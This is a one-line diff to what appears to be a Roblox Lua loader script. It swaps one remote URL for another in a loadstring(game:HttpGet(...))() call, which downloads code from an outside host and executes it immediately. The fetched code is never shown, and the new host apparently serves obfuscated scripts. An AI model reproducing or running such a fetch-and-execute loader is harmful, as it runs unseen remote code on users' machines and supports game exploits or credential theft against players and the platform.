@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://roomcord.dpdns.org/api/loader?id=HL93weGV"))()
+loadstring(game:HttpGet("https://cdn.luaprotect.dev/u/dd5183/zCqd3XRYpZn0qgmx"))()
